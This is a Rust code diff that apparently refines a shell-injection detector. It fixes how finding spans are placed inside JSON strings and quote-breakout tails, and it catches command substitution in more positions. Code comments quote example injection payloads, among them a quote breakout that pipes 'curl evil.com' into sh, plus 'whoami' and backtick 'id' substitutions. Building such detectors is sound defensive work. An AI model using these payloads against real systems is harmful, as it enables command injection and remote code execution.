@@ -1922,6 +1922,24 @@ fn evaluate_slice(slice: &[u8], context: &'static str, best: &mut Option<Finding
 
 /// Linear extractor for JSON string values: every string is checked in full,
 /// so no number or length of decoy strings can hide a later one (#158).
+/// [`evaluate_slice`] on a part of the value read on its own (a quote
+/// breakout's tail, a JSON string), recording what it finds with `place`
+/// applied: the span put back in the value, the context the part was read
+/// in.
+fn evaluate_part(
+    part: &[u8],
+    context: &'static str,
+    best: &mut Option<Finding>,
+    place: impl Fn(Finding) -> Finding,
+) -> Budgets {
+    let mut found = None;
+    let budgets = evaluate_slice(part, context, &mut found);
+    if let Some(f) = found {
+        update_best(best, place(f));
+    }
+    budgets
+}
+
 fn scan_json_strings_for_shell(slice: &[u8], best: &mut Option<Finding>) -> Budgets {
     let mut i = 0usize;
     let mut over_budget = Budgets::NONE;
@@ -1996,7 +2014,20 @@ fn scan_json_strings_for_shell(slice: &[u8], best: &mut Option<Finding>) -> Budg
         };
         let p = ByteProfile::of(val);
         if maybe_matches(&p) {
-            over_budget |= evaluate_slice(val, "json_value", best);
+            // A finding is read from the JSON document (`json_value`,
+            // whatever relation it has), in this string of the value.
+            let span = |f: &Finding| {
+                if has_escape {
+                    start..end
+                } else {
+                    start + f.span.start..start + f.span.end
+                }
+            };
+            over_budget |= evaluate_part(val, "json_value", best, |f| Finding {
+                context: "json_value",
+                span: span(&f),
+                ..f
+            });
             if best.as_ref().is_some_and(|b| b.tier == Tier::High) {
                 return over_budget;
             }
@@ -2098,7 +2129,18 @@ fn detect_window_text(
         && profile.has(ByteClass::DoubleQuote)
         && profile.has_any(SHELL_SEP_MASK)
     {
-        over_budget |= scan_json_strings_for_shell(trimmed_start, &mut best);
+        let at = slice.len() - trimmed_start.len();
+        let mut found = None;
+        over_budget |= scan_json_strings_for_shell(trimmed_start, &mut found);
+        if let Some(f) = found {
+            update_best(
+                &mut best,
+                Finding {
+                    span: f.span.start + at..f.span.end + at,
+                    ..f
+                },
+            );
+        }
         if best.as_ref().is_some_and(|b| b.tier == Tier::High) {
             return (best, over_budget);
         }
@@ -2144,23 +2186,30 @@ fn detect_window_text(
                     // Allow a short unquoted arg tail after a closing quote before a shell
                     // command separator (e.g. `' x; curl evil.com|sh #` or `" -v; whoami #`),
                     // rejecting random ciphertext noise containing `)`, `(`, `@`, `?`.
+                    // A command substitution runs wherever it is: glued to a word
+                    // (`"a`id``), after glob characters (`"?`id``), inside a
+                    // double-quoted string (`'"a`id``); only the probe's own quote
+                    // (a quoted string again) stops it.
                     let limit = after.len().min(32);
                     let mut k = 0usize;
                     let mut found = None;
+                    let mut separators = true;
                     while k < limit {
                         let c = after[k];
-                        if matches!(c, b';' | b'|' | b'&' | b'\n' | b'\r')
-                            || ((k == 0 || after[k - 1].is_ascii_whitespace())
-                                && (c == b'`' || (c == b'$' && after.get(k + 1) == Some(&b'('))))
+                        if c == b'`'
+                            || (c == b'$' && after.get(k + 1) == Some(&b'('))
+                            || (separators && matches!(c, b';' | b'|' | b'&' | b'\n' | b'\r'))
                         {
                             found = Some(&after[k..]);
                             break;
                         }
-                        if c == quote
-                            || matches!(c, b'(' | b')' | b'[' | b']' | b'@' | b'?' | b'<' | b'>')
+                        if c == quote {
+                            break;
+                        }
+                        if matches!(c, b'(' | b')' | b'[' | b']' | b'@' | b'?' | b'<' | b'>')
                             || !(c.is_ascii_graphic() || matches!(c, b' ' | b'\t'))
                         {
-                            break;
+                            separators = false;
                         }
                         k += 1;
                     }
@@ -2177,7 +2226,11 @@ fn detect_window_text(
                         &cand[..cand.len().min(2048)]
                     };
                     probes += 1;
-                    over_budget |= evaluate_slice(probe_slice, ctx, &mut best);
+                    let at = pos + 1 + (after.len() - cand.len());
+                    over_budget |= evaluate_part(probe_slice, ctx, &mut best, |f| Finding {
+                        span: f.span.start + at..f.span.end + at,
+                        ..f
+                    });
                     if best.as_ref().is_some_and(|b| b.tier == Tier::High) {
                         return (best, over_budget);
                     }
